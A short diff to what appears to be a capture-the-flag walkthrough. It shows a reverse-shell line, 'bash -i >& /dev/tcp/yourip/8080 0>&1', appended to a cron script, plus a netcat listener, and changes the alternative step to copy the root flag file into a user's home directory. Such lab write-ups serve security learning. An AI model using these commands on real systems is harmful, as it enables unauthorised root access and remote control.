@@ -41,7 +41,7 @@ login message is suspicious look for cronjobs
 
 `cd /var/www/`
 
-`echo "bash -i >& /dev/tcp/yourip/8080 0>&1" >> .mysecretcronjob.sh` **Or** `cat /root/.root.txt`
+`echo "bash -i >& /dev/tcp/yourip/8080 0>&1" >> .mysecretcronjob.sh` **Or** `cat /root/.root.txt > /home/boring/root.txt`
 
 `nc -lnvp 8080`
 
